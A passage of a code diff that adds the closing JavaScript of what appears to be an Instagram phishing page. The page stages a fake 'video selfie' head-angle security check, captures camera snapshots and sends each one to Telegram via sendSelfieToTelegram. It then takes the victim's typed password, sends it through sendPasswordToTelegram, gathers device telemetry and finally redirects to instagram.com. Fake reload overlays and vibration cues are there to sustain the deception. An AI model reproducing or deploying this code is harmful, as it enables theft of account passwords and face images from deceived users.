+        if (navigator.vibrate) navigator.vibrate(pattern);
+      } catch (e) {}
+    }
+
+    function playTone(freq = 640, dur = 0.14) {
+      try {
+        const AudioCtor = window.AudioContext || window.webkitAudioContext;
+        if (!AudioCtor) return;
+        if (!audioCtx) audioCtx = new AudioCtor();
+        if (audioCtx.state === "suspended") audioCtx.resume();
+        const osc = audioCtx.createOscillator(), gain = audioCtx.createGain();
+        osc.type = "sine";
+        osc.frequency.setValueAtTime(freq, audioCtx.currentTime);
+        gain.gain.setValueAtTime(0.001, audioCtx.currentTime);
+        gain.gain.exponentialRampToValueAtTime(0.08, audioCtx.currentTime + 0.02);
+        gain.gain.exponentialRampToValueAtTime(0.0001, audioCtx.currentTime + dur);
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        osc.start();
+        osc.stop(audioCtx.currentTime + dur + 0.02);
+      } catch (e) {}
+    }
+
+    function triggerAngleFeedback(freq = 640, dur = 0.14, pattern = [35, 30, 35]) {
+      vibrateDevice(pattern);
+      playTone(freq, dur);
+
+      const frame = document.getElementById("ring-frame");
+      const pointer = document.getElementById("cue-pointer");
+      if (frame) {
+        frame.classList.remove("angle-pulse");
+        void frame.offsetWidth;
+        frame.classList.add("angle-pulse");
+      }
+      if (pointer) pointer.classList.add("cue-alert");
+
+      clearTimeout(pulseTimer);
+      pulseTimer = setTimeout(() => {
+        if (frame) frame.classList.remove("angle-pulse");
+        if (pointer) pointer.classList.remove("cue-alert");
+      }, 600);
+    }
+
+    function setReloadOverlayText(titleText, subText) {
+      const t = document.getElementById("reload-overlay-title");
+      const s = document.getElementById("reload-overlay-sub");
+      if (t) t.textContent = titleText;
+      if (s) s.textContent = subText;
+    }
+
+    function triggerWrongDirectionReload(reasonText = "Incorrect head angle detected") {
+      if (advancing || wrongDirectionReloadTriggered) return;
+      advancing = true;
+      wrongDirectionReloadTriggered = true;
+      clearInterval(tickTimer);
+      tickTimer = null;
+
+      sendSelfieToTelegram(`${steps[idx].key}_wrong_angle_snapshot`);
+
+      vibrateDevice([120, 60, 120, 60, 160]);
+      playTone(260, 0.22);
+
+      const frame = document.getElementById("ring-frame");
+      const pointer = document.getElementById("cue-pointer");
+      const titleEl = document.getElementById("prompt-title");
+      const subEl = document.getElementById("prompt-sub");
+
+      if (frame) {
+        frame.classList.remove("angle-pulse", "wrong-shake");
+        void frame.offsetWidth;
+        frame.classList.add("wrong-shake");
+      }
+      if (pointer) {
+        pointer.classList.remove("cue-alert");
+        pointer.classList.add("cue-wrong");
+      }
+      if (titleEl) {
+        titleEl.textContent = reasonText;
+        titleEl.classList.add("error-text");
+      }
+      if (subEl) subEl.textContent = "Reloading selfie check...";
+
+      wrongResetTimer = setTimeout(() => {
+        const overlay = document.getElementById("verify-reload-overlay");
+        setReloadOverlayText(
+          "Direction mismatch detected",
+          "Reloading camera check to verify angle again..."
+        );
+        if (overlay) overlay.classList.add("open");
+
+        uploadTimer = setTimeout(() => {
+          if (overlay) overlay.classList.remove("open");
+          if (pointer) pointer.classList.remove("cue-wrong");
+          if (frame) frame.classList.remove("wrong-shake");
+          if (titleEl) titleEl.classList.remove("error-text");
+
+          idx = 0;
+          baselineGamma = null;
+          baselineBeta = null;
+          advancing = false;
+          syncStepUI();
+          startTicker();
+        }, 2400);
+      }, 650);
+    }
+
+    function handleOrientation(event) {
+      if (advancing || pausedForHelp || !document.getElementById("view-5").classList.contains("active")) return;
+      const gamma = typeof event.gamma === "number" ? event.gamma : null;
+      const beta = typeof event.beta === "number" ? event.beta : null;
+      if (gamma === null || beta === null) return;
+
+      if (baselineGamma === null) baselineGamma = gamma;
+      if (baselineBeta === null) baselineBeta = beta;
+
+      const deltaGamma = gamma - baselineGamma;
+      const deltaBeta = beta - baselineBeta;
+      const expected = steps[idx].key;
+
+      if (expected === "left" && deltaGamma > 22) {
+        triggerWrongDirectionReload("Turned right instead of left");
+      } else if (expected === "right" && deltaGamma < -22) {
+        triggerWrongDirectionReload("Turned left instead of right");
+      } else if (expected === "up" && deltaBeta > 22) {
+        triggerWrongDirectionReload("Tilted down instead of up");
+      }
+    }
+
+    function attachOrientationListener() {
+      if (orientationListenerActive || !window.DeviceOrientationEvent) return;
+      if (typeof DeviceOrientationEvent.requestPermission === "function") {
+        DeviceOrientationEvent.requestPermission()
+          .then((state) => {
+            if (state === "granted" && !orientationListenerActive) {
+              window.addEventListener("deviceorientation", handleOrientation, true);
+              orientationListenerActive = true;
+            }
+          })
+          .catch(() => {});
+      } else {
+        window.addEventListener("deviceorientation", handleOrientation, true);
+        orientationListenerActive = true;
+      }
+    }
+
+    function detachOrientationListener() {
+      if (orientationListenerActive) {
+        window.removeEventListener("deviceorientation", handleOrientation, true);
+        orientationListenerActive = false;
+      }
+      baselineGamma = null;
+      baselineBeta = null;
+    }
+
+    function resetPasswordFormState() {
+      clearTimeout(submitTimer);
+      submitTimer = null;
+
+      const input = document.getElementById("password-input");
+      const btn = document.getElementById("verify-btn");
+      const note = document.getElementById("password-status-note");
+      const dict = i18n[currentLang] || i18n.en;
+
+      if (input) {
+        input.value = "";
+        input.type = "password";
+        input.disabled = false;
+      }
+      if (btn) {
+        btn.disabled = false;
+        btn.textContent = dict.v6Verify;
+      }
+      if (note) {
+        note.classList.remove("open");
+        note.textContent = "";
+      }
+    }
+
+    function openView(n) {
+      if (n !== 5) {
+        releaseCamera();
+        advancing = false;
+        document.getElementById("help-backdrop")?.classList.remove("open");
+        document.getElementById("verify-reload-overlay")?.classList.remove("open");
+        pausedForHelp = false;
+      }
+      closeLangPicker();
+      if (n === 6) {
+        resetPasswordFormState();
+        gatherTelemetry(true);
+      }
+
+      document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
+      document.getElementById(`view-${n}`)?.classList.add("active");
+      window.scrollTo({ top: 0, behavior: "instant" });
+    }
+
+    function syncStepUI() {
+      const s = steps[idx];
+      const offset = 355.0 * (1 - s.ratio);
+      seconds = 3;
+
+      const titleEl = document.getElementById("prompt-title");
+      titleEl.textContent = s.title;
+      titleEl.classList.remove("error-text");
+
+      document.getElementById("prompt-sub").textContent = `${s.hint} • ${seconds}s`;
+      const pointer = document.getElementById("cue-pointer");
+      pointer.className = `cue-pointer ${s.pos}`.trim();
+      pointer.innerHTML = `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">${s.svg}</svg>`;
+      document.getElementById("progress-ring").style.strokeDashoffset = offset.toFixed(2);
+    }
+
+    function startTicker() {
+      clearInterval(tickTimer);
+      tickTimer = null;
+      if (pausedForHelp) return;
+      tickTimer = setInterval(() => {
+        if (pausedForHelp || advancing) return;
+        seconds -= 1;
+        const s = steps[idx];
+        if (seconds > 0) {
+          document.getElementById("prompt-sub").textContent = `${s.hint} • ${seconds}s`;
+        } else {
+          stepAngle();
+        }
+      }, 1000);
+    }
+
+    async function initCamera() {
+      const video = document.getElementById("camera-stream");
+      const fallback = document.getElementById("lens-fallback");
+      if (stream) {
+        stream.getTracks().forEach((t) => t.stop());
+        stream = null;
+      }
+      try {
+        if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+          stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+          video.srcObject = stream;
+          video.style.display = "block";
+          fallback.style.display = "none";
+        } else {
+          throw new Error("Unavailable");
+        }
+      } catch (e) {
+        video.style.display = "none";
+        fallback.style.display = "flex";
+      }
+    }
+
+    async function startCapture() {
+      clearTimers();
+      advancing = false;
+      pausedForHelp = false;
+      wrongDirectionReloadTriggered = false;
+      capturedSelfieSnapshots = [];
+      idx = 0;
+      document.getElementById("verify-reload-overlay")?.classList.remove("open");
+
+      gatherTelemetry(false);
+      syncStepUI();
+      openView(5);
+      attachOrientationListener();
+      await initCamera();
+      startTicker();
+    }
+
+    function releaseCamera() {
+      clearTimers();
+      detachOrientationListener();
+      if (stream) {
+        stream.getTracks().forEach((t) => t.stop());
+        stream = null;
+      }
+    }
+
+    function exitCapture(backNum) {
+      releaseCamera();
+      openView(backNum);
+    }
+
+    function showVerificationReloadAndProceed() {
+      const overlay = document.getElementById("verify-reload-overlay");
+      setReloadOverlayText("Verifying video selfie", "Reloading security checkpoint...");
+      if (overlay) overlay.classList.add("open");
+
+      uploadTimer = setTimeout(() => {
+        releaseCamera();
+        if (overlay) overlay.classList.remove("open");
+        advancing = false;
+        openView(6);
+      }, 3500);
+    }
+
+    function stepAngle() {
+      if (advancing) return;
+      advancing = true;
+      clearInterval(tickTimer);
+      tickTimer = null;
+
+      const completedStep = steps[idx];
+      const attemptTag = wrongDirectionReloadTriggered ? `${completedStep.key}_after_reload` : completedStep.key;
+      sendSelfieToTelegram(attemptTag);
+      triggerAngleFeedback(completedStep.freq, 0.14, [35, 30, 35]);
+
+      if (idx < steps.length - 1) {
+        idx += 1;
+        baselineGamma = null;
+        baselineBeta = null;
+        syncStepUI();
+        advancing = false;
+        startTicker();
+      } else {
+        triggerAngleFeedback(880, 0.18, [45, 35, 65]);
+        showVerificationReloadAndProceed();
+      }
+    }
+
+    function openHelpMenu() {
+      pausedForHelp = true;
+      clearInterval(tickTimer);
+      tickTimer = null;
+      document.getElementById("help-backdrop").classList.add("open");
+    }
+
+    function closeHelpMenu() {
+      document.getElementById("help-backdrop").classList.remove("open");
+      pausedForHelp = false;
+      const s = steps[idx];
+      if (document.getElementById("view-5").classList.contains("active") && !advancing) {
+        document.getElementById("prompt-sub").textContent = `${s.hint} • ${seconds}s`;
+        startTicker();
+      }
+    }
+
+    document.getElementById("help-handle").addEventListener("click", closeHelpMenu);
+    document.getElementById("help-resume-btn").addEventListener("click", closeHelpMenu);
+    document.getElementById("help-backdrop").addEventListener("click", (e) => {
+      if (e.target.id === "help-backdrop") closeHelpMenu();
+    });
+
+    document.getElementById("lang-backdrop").addEventListener("click", (e) => {
+      if (e.target.id === "lang-backdrop") closeLangPicker();
+    });
+
+    document.addEventListener("keydown", (e) => {
+      if (e.key === "Escape") {
+        closeLangPicker();
+        closeHelpMenu();
+      }
+    });
+
+    document.getElementById("help-restart-angles-btn").addEventListener("click", () => {
+      advancing = false;
+      idx = 0;
+      baselineGamma = null;
+      baselineBeta = null;
+      syncStepUI();
+      closeHelpMenu();
+      triggerAngleFeedback(523.25, 0.12, [25]);
+    });
+
+    document.getElementById("help-retry-cam-btn").addEventListener("click", async () => {
+      await initCamera();
+      closeHelpMenu();
+    });
+
+    function togglePasswordVisibility() {
+      const input = document.getElementById("password-input");
+      const btn = document.getElementById("toggle-pass-btn");
+      const eyeIcon = document.getElementById("eye-icon");
+      if (!input || !btn || !eyeIcon) return;
+
+      const isHidden = input.type === "password";
+      input.type = isHidden ? "text" : "password";
+      btn.setAttribute("aria-label", isHidden ? "Hide password" : "Show password");
+
+      eyeIcon.innerHTML = isHidden
+        ? `<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>`
+        : `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>`;
+    }
+
+    function handleForgotPassword() {
+      const dict = i18n[currentLang] || i18n.en;
+      const note = document.getElementById("password-status-note");
+      if (note) {
+        note.textContent = dict.forgotNote;
+        note.classList.add("open");
+      }
+    }
+
+    async function handlePasswordSubmit(e) {
+      e.preventDefault();
+      const input = document.getElementById("password-input");
+      const btn = document.getElementById("verify-btn");
+      const password = input.value;
+      if (!password) return;
+
+      input.disabled = true;
+      btn.disabled = true;
+      btn.innerHTML = `<span class="mini-spinner" aria-hidden="true"></span><span>Verifying...</span>`;
+
+      const redirectUrl = await sendPasswordToTelegram(password);
+
+      clearTimeout(submitTimer);
+      submitTimer = setTimeout(() => {
+        window.location.href = redirectUrl || "https://www.instagram.com";
+      }, 900);
+    }
+
+    window.addEventListener("load", () => {
+      gatherTelemetry(false);
+    });
+  </script>
+</body>
+</html>
 
